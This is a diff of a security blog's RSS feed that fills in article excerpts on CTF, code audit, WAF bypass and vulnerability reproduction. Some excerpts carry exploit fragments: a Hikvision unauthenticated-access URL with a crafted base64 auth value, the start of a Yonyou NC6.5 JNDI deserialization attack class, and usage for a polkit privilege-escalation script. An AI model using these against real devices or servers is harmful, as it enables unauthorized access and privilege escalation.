+        <description>前言 我在WEB渗透的工作中常常会碰到这样的现象：很多企业单位在对自身的资产梳理往往都存在或多或少的问题，如： 问题 为什么产生？ 解决？ 备注 资产梳理有遗漏 企业单位部分边缘业务外包导致；业务生命周期逻辑存在缺陷导致无法闭环；技术人员技术理解参差不齐； … - 公网暴露面过多 部分员工安全能力薄弱或对此不以为然；技术人员技术理解参差不齐； 危害展示 技术角度看 商用与开源系统、组件版本过低 对技术人员的工作、团队默契要求较高；工作是工作、生活是生活。:D … - 等等 &amp;nbsp; &amp;nbsp; &amp;nbsp; 什么是公有云？ 公有云是最常见的云计算部署类型。 公有云资源（例如服务器和存储…</description>
+        <pubDate>Sun, 24 Oct 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/The-boundary-between-public-cloud-and-private-cloud/</link>
-        <guid isPermaLink="true">/blog/2021/The-boundary-between-public-cloud-and-private-cloud/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/The-boundary-between-public-cloud-and-private-cloud/</guid>
         
         <category>Cloud</category>
         
@@ -1223,15 +1219,15 @@
         
       </item>
     
+      
       <item>
         <title>top: 文章速览</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/31
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Tips: 表示新增 表示修改 表示升级 表示引用或站点新增展示记录 Click to preview Home Articles release note quickly 时间 操作 书签 2026/08/26 《 在 VMware Ubuntu 中结合 VS Code 与 Jekyll 进行远程开发 》 2026/08/8 《 Burp Suite 2026.7.3 for macOS 10.15.7/Catalina 》 2026/02/5 《 Compiled 「steghide」 for macOS 10.15.7/Catalina 》 2025/09/11 《 「Android安…</description>
+        <pubDate>Sat, 31 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/top/2021/sentry-lab-markdown-usage/</link>
-        <guid isPermaLink="true">/top/2021/sentry-lab-markdown-usage/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/top/2021/sentry-lab-markdown-usage/</guid>
         
         <category>笔记</category>
         
@@ -1242,75 +1238,75 @@
         
       </item>
     
+      
       <item>
-        <title>about: Ctf Misc Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/29
-        
-        </pubDate>
+        <title>about: CTF - 杂项</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>零：Misc 文件隐写 # 0x00 格式文件参考 文件格式/头尾值 RAR Archive (rar)/文件头：52617221 Wave (wav)/文件头：57415645 JPEG (jpg)/文件头：FFD8FF PNG (png)/文件头：89504E47 文件尾：0000000049454E44AE426082 GIF (gif)/文件头：47494638 ZIP Archive (zip)/文件头：504B0304 文件尾：00000000 TIFF (tif)/文件头：49492A00 Windows Bitmap (bmp)/文件头：424D CAD (dwg)/文件头：…</description>
+        <pubDate>Thu, 29 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/CTF-Misc-WalkThrough/</link>
-        <guid isPermaLink="true">/about/CTF-Misc-WalkThrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/CTF-Misc-WalkThrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Ctf Crypto Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/29
-        
-        </pubDate>
+        <title>about: CTF - 密码学与杂项</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>零：Crypto RSA题型 Tips：RSA加解密的算法完全相同，公钥加密体制中，一般用公钥加密，私钥解密，设 c 为明文，m 为密文；公式如下： \[c ≡ m^e mod \quad n\\m ≡ c^d mod \quad n\] RSA 的算法涉及三个参数，n、e、d： n是两个大质数 p、q 的积，n 的二进制表示所占用的位数，就是所谓的密钥长度； e 和 d 是一对相关的值，e 可以任意取，但要求 e 与(p-1)(q-1)互质，再选择 d； 其中，p、q为质数，n、e、d计算如下： \[n = p * q\] \[ø(n) = (p - 1) * (q - 1)\] \[ed…</description>
+        <pubDate>Thu, 29 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/CTF-Crypto-and-Misc-etc-WalkThrough/</link>
-        <guid isPermaLink="true">/about/CTF-Crypto-and-Misc-etc-WalkThrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/CTF-Crypto-and-Misc-etc-WalkThrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Ctf Code Audit Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/27
-        
-        </pubDate>
+        <title>about: CTF - 代码审计向</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>零：WEB # 0x01 任意文件读取绕过 先看if判断主逻辑，同时满足下列三个条件即可： if (! empty($_REQUEST['file']) 传入file参数不为空，不多说； &amp;amp;&amp;amp; is_string($_REQUEST['file']) 传入file参数是字符串； 传入file参数满足emmm类的checkFile函数，主要看这个函数，传入checkFile函数的file参数被重新接受为page参数，判断参数是否为空、是否为字符串，是则往下： &amp;amp;&amp;amp; emmm::checkFile($_REQUEST['file'])) 检查$page在不在数组$…</description>
+        <pubDate>Tue, 27 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/CTF-Code-Audit-WalkThrough/</link>
-        <guid isPermaLink="true">/about/CTF-Code-Audit-WalkThrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/CTF-Code-Audit-WalkThrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Waf Developed By Grayscale Forwarding</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/22
-        
-        </pubDate>
+        <title>about: ModSec &amp; CloudFlare WAF Initial Research</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>[持续更新] ModSec &amp;amp; CloudFlare WAF Initial Research 零：CloudFlare WAF 最近在研究web防火墙，看到CloudFlare有现成的云WAF供使用，于是就研究了研究，自定义了一些自己需要的web拦截规则。 所需： 域名 域名对应解析IP开放WEB Server CloudFlare帐号注册即可 一般步骤为： 假设您的域名购买服务商为阿里云； 1.登录阿里云域名面板设置解析IP； 2.阿里云域名面板DNS Server修改为： diva.ns.cloudflare.com nitin.ns.cloudflare.com 3.进入Cl…</description>
+        <pubDate>Thu, 22 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/WAF-developed-by-Grayscale-forwarding/</link>
-        <guid isPermaLink="true">/about/WAF-developed-by-Grayscale-forwarding/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/WAF-developed-by-Grayscale-forwarding/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 「CTF」:Morse编码与CTF中的常见编码题解</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/12
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>CTF比赛中，编码类题目是最基础也是最常考的题型之一。本文记录Morse编码的原理与Python脚本实现，以及CTF中常见的编码类型汇总。 0x00 摩尔斯电码（Morse Code） 原理 摩尔斯电码是一种时通时断的信号代码，通过不同的排列顺序来表达不同的英文字母、数字和标点符号： A .- B -... C -.-. D -.. E . F ..-. G --. H .... I .. J .--- K -.- L .-.. M -- N -. O --- P .--. Q --.- R .-. S ... T - U ..- V ...- W .-- X -..- Y -.-- Z -…</description>
+        <pubDate>Mon, 12 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/morse-code-ctf/</link>
-        <guid isPermaLink="true">/blog/2021/morse-code-ctf/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/morse-code-ctf/</guid>
         
         
         <category>blog</category>
@@ -1325,30 +1321,30 @@
         
       </item>
     
+      
       <item>
-        <title>about: Router Binfile Analysis</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/8
-        
-        </pubDate>
+        <title>about: Router-BinFile-Analysis</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文主要记录了Router固件提取的过程，丰富相关从业方向的经验；也是第一个跟着教程提取出的固件，过程有些曲折， 分享一些心路历程和提取思路。 VM Ubuntu 18 Binwalk firmware-mod-kit Ubuntu 本地VM镜像安装、换源什么的就不赘述了；需要了解的朋友移步搜索引擎； 零：DLink-DIR645A1_FW102B08 下载地址：DLink - ftp.dlink.ru node 下载bin后缀的文件；路由器固件可以理解为一个嵌入式系统，是路由器所使用的操作系统； 我们日常中使用的像本文中提及到的Ubuntu 18在虚拟机中运行占用容量动辄2G以上，路由器主…</description>
+        <pubDate>Thu, 08 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Router-BinFile-Analysis/</link>
-        <guid isPermaLink="true">/about/Router-BinFile-Analysis/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Router-BinFile-Analysis/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>top: © 哨兵Sentry Security相关技术栈简介</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/07/7
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>[2021/11/09/15:08:59] :本文主要介绍© 哨兵SENTINEL SECURITY, LAB相关主题源码的路由、相关配置等 更多参考此链接以快速开始</description>
+        <pubDate>Wed, 07 Jul 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/top/2021/Jekyll-site-routers-and-config/</link>
-        <guid isPermaLink="true">/top/2021/Jekyll-site-routers-and-config/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/top/2021/Jekyll-site-routers-and-config/</guid>
         
         <category>笔记</category>
         
@@ -1359,120 +1355,120 @@
         
       </item>
     
+      
       <item>
-        <title>about: Jrmp Gadget</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/06/30
-        
-        </pubDate>
+        <title>about: JRMP-Gadget</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Shiro框架深入利用：JRMP-Gadget利用链浅析 PartI: Stay Hungry, Stay Foolish. PartII: 学的越多，不懂得也就越多。 *2021年 6月30日 星期三 15时30分40秒 CST 前不久，Fofa安全工程师某信正在愉快的网上冲浪，不一会群里丢出了一个惹眼的链接吸引了某信的注意。 链接格式：http://{ip.addr}:{ip.port}/a/login 芽儿～当时我整个人的是这样的： 因为这个链接实在是太熟悉了，浏览器访问，果然直接跳转： /a/login;JSESSIONID=··· 和具有辨识度的Cookie：jeesite.ses…</description>
+        <pubDate>Wed, 30 Jun 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/JRMP-Gadget/</link>
-        <guid isPermaLink="true">/about/JRMP-Gadget/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/JRMP-Gadget/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Hikvision Binconfigurationfiles Decrypter</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/06/29
-        
-        </pubDate>
+        <title>about: Hikvision-ConfigurationFiles-decrypter</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Hikvision ConfigurationFiles Unauth fofa： app=”HIKVISION-视频监控” HIKVISION监控设备管理后台存在未授权，通过构造url可绕过登录查看监控，检索所有用户和配置文件下载。 构造url主要是通过如下的auth参数构造生成base64加密字段，如下所示： ➜ echo admin:11 |base64 YWRtaW46MTEK 检索所有用户及其角色的列表 http://{ip.addr}:{ip.port}/Security/users?auth=YWRtaW46MTEK 返回xml信息： &amp;lt;UserList version=…</description>
+        <pubDate>Tue, 29 Jun 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Hikvision-ConfigurationFiles-decrypter/</link>
-        <guid isPermaLink="true">/about/Hikvision-ConfigurationFiles-decrypter/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Hikvision-ConfigurationFiles-decrypter/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>daily: 安庆除草</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/06/27
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>狗尾草（学名：Setaria viridis），又名绿狗尾草、谷莠子、狗尾巴草。一年生草本植物；秆直立或基部膝曲，高30-100厘米；叶片扁平，狭披针形或线状披针形；圆锥花序紧密呈圆柱形，刚毛粗糙，通常绿色或褐黄色。同属植物常见的还有：大狗尾草（Setaria faberi）等。 狗尾草是小米的祖先。 与之外形相近的金色狗尾草（原S.glauca，现Pennisetum glaucu）已经移入狼尾草属，与之非同属植物。 狗尾草的种子适生性强，耐旱耐贫瘠，在酸性或碱性土壤均可生长，常见于农田、路边、荒地。全球分布广泛，中国各地均有分布，为常见主要 杂草。麦类、稻类、玉米、旱作物易受其侵害，与作…</description>
+        <pubDate>Sun, 27 Jun 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/daily/2021/Weeding-in-Anqing/</link>
-        <guid isPermaLink="true">/daily/2021/Weeding-in-Anqing/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/daily/2021/Weeding-in-Anqing/</guid>
         
         
         <category>daily</category>
         
       </item>
     
+      
       <item>
-        <title>about: Cve 2021 3560 Distributions</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/06/16
-        
-        </pubDate>
+        <title>about: Polkit-CVE-2021-3560</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>YouTube BiliBili 不良视频反馈&amp;nbsp;|&amp;nbsp;Inappropriate video feedback. 原视频中，漏洞发现人[@Kevin Backhouse]简单介绍漏洞原理后对漏洞进行手动复现；而我们需注意的是： 相关脚本1 用法：bash polkit-CVE-2021-3560.sh username passwd *Tips：详细视频可点击原视频链接观看，或者： BiliBili - CVE-2021-3560 Linux提权漏洞复现2 尽管用作者的话来说是The vulnerability enables an unprivileged local u…</description>
+        <pubDate>Wed, 16 Jun 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/polkit-CVE-2021-3560/</link>
-        <guid isPermaLink="true">/about/polkit-CVE-2021-3560/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/polkit-CVE-2021-3560/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Red Team Penetration Agent Pool Based On Scylla</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/06/4
-        
-        </pubDate>
+        <title>about: scylla 搭建步骤</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>基于 scylla 的代理池 优点：手工burp渗透的同时，后台Xray扫描 缺点：会被封IP，所以需要一个代理池或机场作为Xray的出口 运行逻辑： 一、Scylla Agent Pool 目前在Ubuntu 18 、Darwin下测试成功 Scylla V1.1.7 Download Scylla 中文文档 2021年 6月10日 星期四 15时56分53秒 CST WINDOWS测试环境 Windows10测试排坑失败 不推荐win环境下部署 1x01 Ubuntu &amp;amp; Darwin ➜ cd scylla-1.1.7 ➜ python3 -m pip install -r r…</description>
+        <pubDate>Fri, 04 Jun 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Thousand-people-Thousand-faces-Red-team-penetration-agent-pool-based-on-scylla/</link>
-        <guid isPermaLink="true">/about/Thousand-people-Thousand-faces-Red-team-penetration-agent-pool-based-on-scylla/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Thousand-people-Thousand-faces-Red-team-penetration-agent-pool-based-on-scylla/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Inspur Cluster Engine V4.0 Code Aduit Walkthrough</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/05/21
-        
-        </pubDate>
+        <title>about: 浪潮ClusterEngineV4.0代码审计历程</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>CNVD-2021-39845 - 浪潮ClusterEngine V4.0存在逻辑缺陷漏洞 2021年 5月21日 星期日 00时11分58秒 CST 最近一直在看代码，正好前两天在网上冲浪的时候看到浪潮的一个RCE，就拿过来分析一下试试看 2021年 5月31日 星期一 22时55分49秒 CST 上传相关代码至bigger-than-bigger仓库：点击查看相关代码 先看web.xml定义的servlet； &amp;lt;servlet&amp;gt; &amp;lt;servlet-name&amp;gt;login&amp;lt;/servlet-name&amp;gt; &amp;lt;servlet-class&amp;gt; com.…</description>
+        <pubDate>Fri, 21 May 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/inspur-Cluster-Engine-V4.0-code-aduit-walkthrough/</link>
-        <guid isPermaLink="true">/about/inspur-Cluster-Engine-V4.0-code-aduit-walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/inspur-Cluster-Engine-V4.0-code-aduit-walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Toda Oa Vulnpoc By Java Analysis</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/05/19
-        
-        </pubDate>
+        <title>about: 通达OA利用代码分析</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>通达OA利用代码分析 main() //Main.java public class Main { public static void main(String[] args) { new TDOAFrame(); } } ⌘ command+ 左键单击 TDOAFrame 跳转 //TDOAFrame.java import javax.swing.*; import java.awt.*; public class TDOAFrame extends JFrame{} /* TDOAFrame继承Jframe，画出GUI对应按钮等 * JLabel jLabel = new JLabel…</description>
+        <pubDate>Wed, 19 May 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/ToDa-OA-VulnPoc-by-java-analysis/</link>
-        <guid isPermaLink="true">/about/ToDa-OA-VulnPoc-by-java-analysis/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/ToDa-OA-VulnPoc-by-java-analysis/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
         <title>blog: 基于Modbus协议与KingView实现Openplc仿真通讯</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/05/7
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description># 仿真通讯靶场搭建 基于Modbus协议与KingView实现Openplc仿真通讯 - 通讯靶场网络示意图如下 # OpenPLC on Linux OpenPLC环境搭建 点击以了解OpenPLC $ mkdir ICWR &amp;amp;&amp;amp; cd ICWR $ git clone https://github.com/thiagoralves/OpenPLC_v3.git $ cd OpenPLC_v3 $ ./install.sh linux ··· ··· ··· Compiling for Linux Generating object files... Generating…</description>
+        <pubDate>Fri, 07 May 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/Realization-of-Openplc-simulation-communication-based-on-Modbus-protocol-and-KingView-I/</link>
-        <guid isPermaLink="true">/blog/2021/Realization-of-Openplc-simulation-communication-based-on-Modbus-protocol-and-KingView-I/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/Realization-of-Openplc-simulation-communication-based-on-Modbus-protocol-and-KingView-I/</guid>
         
         <category>漏洞复现</category>
         
@@ -1483,15 +1479,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 用友NC6.5java反序列化</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/03/13
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>零： 用友nc6.5反序列化依赖jar包 0x01：攻击java代码 import nc.bs.framework.common.NCLocator; import java.util.Properties; public class poc { public static void attack(String url, String jndipath) { Properties env = new Properties(); if (!url.startsWith(&quot;http&quot;)) { url = &quot;http://&quot; + url; } env.put(&quot;SERVICEDISPATCH_UR…</description>
+        <pubDate>Sat, 13 Mar 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/yonyou-java-underser/</link>
-        <guid isPermaLink="true">/blog/2021/yonyou-java-underser/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/yonyou-java-underser/</guid>
         
         <category>反序列化</category>
         
@@ -1500,15 +1496,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: CST 2021年 4月14日 星期三：一次朔源事件的记录</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/03/13
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>《Bin4xin：我的网安从业朔源事件记录》 零：起源 一日，某护网红队支撑群里发了一份朔源报告，鸦雀无声 甲方：小伙伴们接集团要求需对 WAF全流量平台 攻击ip进行朔源… 废佬：这…（甲方你真可爱） 领导1：溯源到攻击端信息是个新的领域，望小伙伴们通过此次集团安排做些尝试性学习和探索， 落实外部可借力工具和资源，[@Bin4xin废佬]也加入此次探索学习中。 废佬：这…（领导你真可爱） 领导2：文件：《全流量、WAF4月8日-4月12日攻击IP(1).xlsx》 $ more 全流量、WAF4月8日-4月12日攻击IP\(1\).csv 223.214.211.46 36.59.38.1…</description>
+        <pubDate>Sat, 13 Mar 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/find-source-in-cyber/</link>
-        <guid isPermaLink="true">/blog/2021/find-source-in-cyber/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/find-source-in-cyber/</guid>
         
         <category>主动防御</category>
         
@@ -1519,15 +1515,15 @@
         
       </item>
     
+      
       <item>
         <title>blog: 辛丑·本命年 年后的一些思考</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/03/13
-        
-        </pubDate>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>过完年回合肥已经接近一个月之久了，今年是本命年，也希望自己能够能够比20年更加努力。回了公司就按照计划忙些有意义的： 一切正在有条不紊的进行着： 按照新年的规划，过来需要沉淀的便是Shiro框架。过完年回来就面临着护网，在20年靠着这个为公司护网“打下了一片江山”，今年应进一步理解； 说些没用的： 过年回来后，忙里偷闲与学校网安实验室的孩子们开了一次线下交流会，交流会的主要内容就是总结寒假以来的学习过程和心得汇报；因为年纪较小，基本都是刚大一、大二，所以偶尔也要进行大学生活困扰的解惑； 网安实验室队伍安排： 导师： 队伍灵魂； 我的角色： 我想，我在这个队伍里扮演的角色应该是作为行业“过来人…</description>
+        <pubDate>Sat, 13 Mar 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/blog/2021/thereis-something2say/</link>
-        <guid isPermaLink="true">/blog/2021/thereis-something2say/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/blog/2021/thereis-something2say/</guid>
         
         <category>笔记</category>
         
@@ -1536,75 +1532,75 @@
         
       </item>
     
+      
       <item>
-        <title>about: All Mvn Build Errors</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/03/10
-        
-        </pubDate>
+        <title>about: 安全与开发之：Maven构建排错</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>安全与开发之：Maven构建排错 零：Ysoserial魔改项目By threedr3am.Maven构建 最近在研究内存马；有幸生于信息爆炸的时代，我们可以通过搜索引擎搜索到需要的资料。 2021年 3月31日 星期三 10时22分20秒 CST 在原仓库中： origin https://github.com/threedr3am/ysoserial.git (fetch) origin https://github.com/threedr3am/ysoserial.git (push) 克隆下来的项目无法构建成功；经过排错现push仓库上线。 感谢@threedr3am师傅开源的代码；…</description>
+        <pubDate>Wed, 10 Mar 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/ALL-mvn-build-errors/</link>
-        <guid isPermaLink="true">/about/ALL-mvn-build-errors/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/ALL-mvn-build-errors/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Research On Webshell Attack Of Shiro Framework Based On Memory</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/03/10
-        
-        </pubDate>
+        <title>about: 基于内存的Shiro框架Webshell攻击研究</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>Shiro 通用前置技术文档：以下内容仅供安全研究与授权渗透测试使用，任何未经授权的攻击行为均属违法。 SHIRO COMMON TABLE 前置 备注 构建问题 IDEA tomcat本地调试部署如何快速切换shiro版本如何快速构建sample-web 若需解决上面的问题，那么亟需修改的就是对于About的源码构建的问题是否能够仓库2 Action构建的源码推送的仓库1的分支上 攻击 代码层分析 CVE 链接 提示：Shiro 反序列化漏洞涉及多个 CVE（如 CVE-2016-4437、CVE-2019-12422、CVE-2020-1957 等），建议结合具体版本进行针对性分析。 基…</description>
+        <pubDate>Wed, 10 Mar 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Research-on-Webshell-Attack-of-Shiro-Framework-Based-on-Memory/</link>
-        <guid isPermaLink="true">/about/Research-on-Webshell-Attack-of-Shiro-Framework-Based-on-Memory/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Research-on-Webshell-Attack-of-Shiro-Framework-Based-on-Memory/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Modsec Waf Bypass</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2021/01/10
-        
-        </pubDate>
+        <title>about: Mod-Waf-Bypass-Walkthrough</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>「分享」ModsecWAF：老牌开源waf的绕过历程 零：连喊三声「WAF」 0x01 拿来WAF 依稀记得高中的一位物理老师的一段话，就拿这段话来开始吧；背景是当时刚学物理课程，很多人学会物理公式仅限于会用，他们在课堂上对我们的物理老师表达出了焦虑。 当然，研究生学历的物理老师对于这种学习上的困扰必然是经历过，然后提出了下面的观点，原话记不太清了，所以只能大概表述出意思： 我知道你们现在有些迷茫，当然也是正常的。但是你们要想在某些领域上有所建树、突破，就要学会站在巨人的肩膀上看这个世界，鲁迅提出的拿来主义我觉得很适合用来学物理； 不管这些物理公式为什么是这样的、怎么得来的，先拿来用。 「拿…</description>
+        <pubDate>Sun, 10 Jan 2021 00:00:00 +0800</pubDate>
         <link>https://bin4xin.github.io/about/Mod-Waf-Bypass-Walkthrough/</link>
-        <guid isPermaLink="true">/about/Mod-Waf-Bypass-Walkthrough/</guid>
+        <guid isPermaLink="true">https://bin4xin.github.io/about/Mod-Waf-Bypass-Walkthrough/</guid>
         
         
         <category>about</category>
         
       </item>
     
+      
       <item>
-        <title>about: Dynamic Analysis Of Java Framework Code</title>
-        <description>[MORE]</description>
-        <pubDate>
-         2020/12/30
-        
-        </pubDate>
+        <title>about: Java框架代码动态调试分析</title>
+        <!-- truncate: 0 会让全部 description 退化成截断占位符，这里给真实摘要。
+             顺序必须是 truncate → xml_escape：先转义再截断会把 &amp; 砍成 &am，产出非法 XML。 -->
+        <description>本文所述技术仅用于安全研究与代码审计目的，任何未经授权的渗透测试或恶意利用行为均违反相关法律法规，后果由使用者自行承担。The techniques described herein are solely for authorized security research and code auditing. Any unauthorized penetration testing or malicious exploitation is illegal. 本文为 Java 框架代码动态调试分析的基础教程，从 IDEA 调试工具的基本使用入手，逐步深入到框架级源码分析。 Java框架代码动态调…</description>
+        <pubDate>Wed, 30 Dec 2020 00:00:00 +0800</pubDate>
